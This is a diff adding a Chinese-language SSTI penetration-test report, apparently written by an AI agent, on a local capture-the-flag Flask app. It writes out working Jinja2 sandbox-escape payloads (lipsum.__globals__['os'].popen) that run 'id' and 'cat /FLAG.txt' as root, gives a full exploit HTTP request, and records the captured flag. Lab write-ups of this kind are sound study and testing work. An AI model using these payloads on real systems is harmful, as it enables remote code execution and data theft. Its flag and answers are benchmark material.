@@ -1,0 +1,196 @@
+# Swift Shipping & Transport Inc. SSTI 渗透测试报告
+
+## 1. 测试概述
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:32868/ |
+| 应用名称 | Swift Shipping & Transport Inc. 司机在线申请系统 |
+| 测试类型 | Server-Side Template Injection (SSTI) |
+| 测试时间 | 2026-12-04 14:15 - 14:36 |
+| 执行工具 | Memfit Agent (Yakit 生态) |
+
+## 2. 用户需求
+
+对 Swift Shipping & Transport Inc. 的司机在线申请系统进行 SSTI 渗透测试，通过解析 /application 表单字段、向 /submit POST 端点注入模板引擎语法 payload、识别引擎类型、执行沙箱逃逸链获取远程代码执行能力，最终读取服务器 flag 字符串。
+
+## 3. 执行计划
+
+任务树结构如下：
+
+```
+1. Swift Shipping司机申请表单SSTI渗透测试
+   ├── 1-1. 表单结构与提交协议解析
+   ├── 1-2. Jinja2 SSTI回显确认
+   │   └── 1-2-1. Jinja2语法payload逐字段探测
+   ├── 1-3. SSTI沙箱逃逸与远程代码执行
+   │   ├── 1-3-1. 基础命令执行验证
+   │   └── 1-3-2. flag文件定位与读取
+   ├── 1-4. 旁路注入点验证(降级路径)
+   ├── 1-5. 源码与配置泄露检查
+   └── 1-6. 漏洞证据整理与RISK记录输出
+```
+
+## 4. 子任务执行过程与结果
+
+### 4.1 表单结构与提交协议解析 (Task 1-1)
+
+**目标**：枚举 /application 页面表单字段，确认提交端点与后端技术栈。
+
+**执行结果**：
+
+- /application 表单字段：`name`, `email`, `phone`, `experience`, `license`（共5个）
+- 提交端点：POST /submit，Content-Type: application/x-www-form-urlencoded
+- 后端指纹：Server: Werkzeug/3.1.8 Python/3.10.20 → Flask + Jinja2
+- /about 页面含 Contact Us 表单，但无 action/method 属性，输入框无 name 属性，判定为装饰性表单，无额外注入点
+
+**工具调用**：2次 do_http_request（GET /application、GET /about），均成功返回 200。
+
+### 4.2 Jinja2 语法 payload 逐字段探测 (Task 1-2-1)
+
+**目标**：对5个字段分别注入 `{{7*7}}`，确认 SSTI 回显通路。
+
+**执行结果**：
+
+| 字段 | Payload | 响应含49 | 结论 |
+|------|---------|----------|------|
+| name | `{{7*7}}` | 是 | PASS - SSTI确认 |
+| email | `{{7*7}}` | 否 | FAIL - 不渲染 |
+| phone | `{{7*7}}` | 否 | FAIL - 不渲染 |
+| experience | `{{7*7}}` | 否 | FAIL - 不渲染 |
+| license | `{{7*7}}` | 否 | FAIL - 不渲染 |
+
+模板响应格式为 `Thank you {{name}} for your submission`，仅 name 字段值被渲染进模板上下文。
+
+**工具调用**：6次 do_http_request，均成功。
+
+### 4.3 基础命令执行验证 (Task 1-3-1)
+
+**目标**：使用 Jinja2 沙箱逃逸 payload 验证 RCE 能力。
+
+**执行结果**：
+
+- 成功 payload：`{{lipsum.__globals__['os'].popen('id').read()}}`
+- 响应内容：`uid=0(root) gid=0(root) groups=0(root)`
+- 失败 payload 记录：`{{config.__class__.__init__.__globals__['os'].popen('id').read()}}` 返回 `'dict object' has no attribute 'os'`，因 config 解析为 dict 其 `__class__.__init__` 为 `object.__init__`，globals 不含 os
+
+RCE 通路确认，执行权限为 root。
+
+**工具调用**：2次 do_http_request，均成功。
+
+### 4.4 Flag 文件定位与读取 (Task 1-3-2)
+
+**目标**：通过 RCE 定位并读取 flag 文件。
+
+**执行结果**：
+
+1. `cat /flag` → 响应为空（文件不存在）
+2. `ls /` → 发现根目录存在 `FLAG.txt`
+3. `cat /FLAG.txt` → 成功获取 flag
+
+最终 payload：`{{lipsum.__globals__['os'].popen('cat /FLAG.txt').read()}}`
+
+**获取的 Flag**：
+```
+flag{43509ba5-dc71-4a57-b55d-96e228e4ddfe}
+```
+
+**响应证据文件**：`/home/djx/yakit-projects/temp/http-response-2087696669.txt`
+
+**工具调用**：3次 do_http_request + 1次 cybersecurity-risk 上报。
+
+### 4.5 旁路注入点验证 (Task 1-4)
+
+**目标**：在主路径无回显时测试 HTTP Header、Content-Type 切换、URL 路径参数等旁路注入点。
+
+**执行结果**：跳过。主路径 POST /submit name 字段 Jinja2 SSTI 已在 Task 1-3-1 中确认 RCE（返回 uid=0(root)），降级触发条件不成立。
+
+### 4.6 源码与配置泄露检查 (Task 1-5)
+
+**目标**：探测 /application 应用是否存在源码或配置文件泄露。
+
+**执行结果**：
+
+| 探测点 | HTTP状态码 | 结论 |
+|--------|-----------|------|
+| /.git/config | 404 | 无泄露 |
+| /.env | 404 | 无泄露 |
+| /debug | 404 | 无泄露 |
+| /config | 404 | 无泄露 |
+| /static/css/styles.css | 200 | 正常资源，响应头确认 Werkzeug/3.1.8 Python/3.10.20 |
+
+未发现任何源码泄露、配置泄露或调试端点。
+
+**工具调用**：5次 do_http_request（通过 tool_compose 批量执行），均成功。
+
+### 4.7 漏洞证据整理与 RISK 记录输出 (Task 1-6)
+
+**目标**：整理完整攻击链路并输出漏洞报告。
+
+**执行结果**：
+
+- 完整 SSTI 漏洞报告已通过 directly_answer 交付
+- cybersecurity-risk 已在子任务 1-3-2 中落库（type=rce, severity=high）
+- 报告包含全部7项要素：目标、风险类型、严重度、注入点、引擎、payload、HTTP证据、flag内容、推导链路
+
+## 5. 攻击链路推导
+
+```
+表单字段枚举 → {{7*7}}回显49确认Jinja2 → lipsum.__globals__['os'].popen('id')确认RCE → ls /定位FLAG.txt → cat /FLAG.txt获取flag
+```
+
+各环节详情：
+
+1. **引擎识别**：向 name 字段注入 `{{7*7}}`，响应回显 `49`（算术求值），结合 Server 头 Werkzeug/3.1.8 锁定 Jinja2。
+2. **沙箱逃逸**：`{{lipsum.__globals__['os'].popen('COMMAND').read()}}` 通过 Jinja2 内置 lipsum 对象的 `__globals__` 字典访问 Python `os` 模块，利用 `popen` 执行系统命令并回显 stdout。
+3. **Flag 定位**：先尝试 `cat /flag`（小写）返回空，再 `ls /` 发现实际文件为 `/FLAG.txt`（大写），最终 `cat /FLAG.txt` 成功读取。
+
+## 6. 完整 HTTP 证据
+
+### 6.1 触发 Flag 读取的请求
+
+```http
+POST /submit HTTP/1.1
+Host: 127.0.0.1:32868
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 159
+
+name=%7B%7Blipsum.__globals__%5B%27os%27%5D.popen%28%27cat+%2FFLAG.txt%27%29.read%28%29%7D%7D&email=test%40test.com&phone=1234567890&experience=5&license=DL123
+```
+
+### 6.2 响应体关键片段
+
+```html
+<div class="alert alert-success" role="alert" id="thankyou">
+    Thank you flag{43509ba5-dc71-4a57-b55d-96e228e4ddfe} for your submission.
+    <br>
+    We will contact you shortly.
+</div>
+```
+
+响应状态：HTTP/1.1 200 OK，Server: Werkzeug/3.1.8 Python/3.10.20
+
+## 7. 漏洞概要
+
+| 项目 | 内容 |
+|------|------|
+| 风险类型 | Server-Side Template Injection (SSTI) → Remote Code Execution |
+| 严重度 | Critical |
+| 注入点 | `name` 字段, POST /submit |
+| 模板引擎 | Jinja2 (Flask) |
+| 执行权限 | uid=0(root) |
+| 触发 Payload | `{{lipsum.__globals__['os'].popen('cat /FLAG.txt').read()}}` |
+| Flag | `flag{43509ba5-dc71-4a57-b55d-96e228e4ddfe}` |
+| CWE | CWE-1336 |
+
+## 8. 结论
+
+对 http://127.0.0.1:32868/ 的 Swift Shipping & Transport Inc. 司机在线申请系统完成 SSTI 渗透测试，全链路闭环：
+
+1. 确认 /application 表单 name 字段存在 Jinja2 Server-Side Template Injection 漏洞。
+2. 通过 `lipsum.__globals__['os'].popen` 链实现远程代码执行，获取 root 权限。
+3. 定位并读取 flag 文件 `/FLAG.txt`，成功获取目标 flag。
+4. 漏洞风险已通过 cybersecurity-risk 工具落库，包含完整证据链。
+
+所有子任务（1-1 至 1-6）均已完成，交付物完整无遗漏。
